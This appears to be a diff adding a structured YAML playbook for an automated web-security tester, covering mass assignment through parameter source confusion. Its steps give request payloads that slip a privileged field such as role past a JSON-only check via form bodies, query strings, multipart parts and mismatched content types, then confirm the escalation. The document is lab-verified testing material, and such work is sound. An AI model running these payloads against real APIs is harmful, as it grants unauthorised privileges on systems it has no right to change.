@@ -1,0 +1,127 @@
+schema_version: "1.1.0"
+id: content-type-param-source-confusion
+title: "Parameter source confusion: the check reads one body format, the handler merges all"
+summary: >
+  A validator or property filter often reads the parsed JSON body only, while the handler
+  reads a merged parameter bag (query string + urlencoded form + JSON + multipart), as in
+  Rails params, PHP $_REQUEST, Spring data binding or Express code that spreads req.query
+  and req.body. A privileged property sent where the check does not look (query string,
+  form body, multipart, a second content type) is applied without being checked.
+category: web-appsec
+tags: [mass-assignment, bopla, content-type, parameter-pollution, parser-differential]
+
+target:
+  kind: api
+  base_url_var: TARGET_URL
+
+surface:
+  description: >
+    Applies to an endpoint that refuses or drops a privileged property in a JSON body and
+    accepts the same parameters in another format (form, multipart, query string).
+  required_signals:
+    - web.input.content_type_flexible
+    - access_control.property_level.privileged_field_filtered
+
+variables:
+  - name: TARGET_URL
+    type: uri
+    external: true
+  - name: session_token
+    type: token
+    external: true
+  - name: write_endpoint
+    type: string
+    description: Method + path of the update (e.g. PATCH /api/me).
+  - name: priv_field
+    type: string
+    description: The filtered property (e.g. role).
+  - name: priv_value
+    type: string
+
+workflow_start: map-input-formats
+steps:
+  - id: map-input-formats
+    intent: >
+      Find which formats the update accepts: resend a HARMLESS change as urlencoded form,
+      as multipart, and as a query parameter, and read the object back after each. A
+      format that applies the harmless change is a candidate carrier.
+    impact: state_changing
+    consumes: [TARGET_URL, session_token]
+    payloads:
+      - "PATCH {{write_endpoint}}  Content-Type: application/x-www-form-urlencoded   displayName=probe1"
+      - "PATCH {{write_endpoint}}?displayName=probe2   (JSON body {} or none)"
+      - "PATCH {{write_endpoint}}  multipart/form-data   displayName=probe3"
+    captures:
+      - name: write_endpoint
+        from: derived
+    pivots:
+      on_completion: [baseline-filter]
+
+  - id: baseline-filter
+    intent: >
+      Confirm the control: the privileged field in a JSON body is refused or dropped
+      (read the object back).
+    impact: state_changing
+    consumes: [write_endpoint, priv_field, priv_value]
+    payloads:
+      - "PATCH {{write_endpoint}}  application/json  {\"{{priv_field}}\":\"{{priv_value}}\"}   expect: 403/422 or unchanged"
+    success_indicators:
+      - kind: http
+        status: 403
+        match: "refused, or the read-back shows the field unchanged"
+        confidence: high
+    pivots:
+      on_success: [move-the-field]
+      on_failure: [done-negative]
+
+  - id: move-the-field
+    intent: >
+      Send the privileged field in each carrier format that applied the harmless change,
+      alone and alongside a harmless JSON body. Read the object back after each.
+    impact: state_changing
+    consumes: [write_endpoint, priv_field, priv_value]
+    payloads:
+      - "Form body:      application/x-www-form-urlencoded   displayName=x&{{priv_field}}={{priv_value}}"
+      - "Query string:   PATCH {{write_endpoint}}?{{priv_field}}={{priv_value}}   with JSON body {\"displayName\":\"x\"}"
+      - "Multipart:      multipart/form-data part name={{priv_field}}"
+      - "Content-Type mismatch: JSON text sent as text/plain or application/x-www-form-urlencoded (validator skips non-JSON; handler sniffs)"
+      - "Nested/bracket forms: {{priv_field}}[]={{priv_value}} , user[{{priv_field}}]={{priv_value}} (Rails, PHP)"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "read-back shows priv_field = priv_value"
+        confidence: high
+    pivots:
+      on_success: [confirm-privilege]
+      on_failure: [done-negative]
+
+  - id: confirm-privilege
+    intent: Use the new privilege on a route that refused you before; record both responses.
+    impact: state_changing
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "a privileged route that returned 403 before now succeeds"
+        confidence: high
+    pivots:
+      on_success: [done-positive]
+      on_failure: [done-negative]
+
+  - id: done-positive
+    intent: Terminal - the check and the handler read parameters from different sources.
+    impact: read_only
+
+  - id: done-negative
+    intent: >
+      Terminal - the check runs on the merged parameters (or other formats are refused).
+      Reach it only after every carrier format was read back.
+    impact: read_only
+
+verified_against:
+  provenance: lab_verified
+  target_lab: labs/reference/content-type-param-source-confusion.lab.mjs
+  date: "2026-12-06"
+
+references:
+  - "OWASP API Security Top 10 2023: API3 Broken Object Property Level Authorization"
+  - "CWE-915, CWE-436 (Interpretation Conflict)"
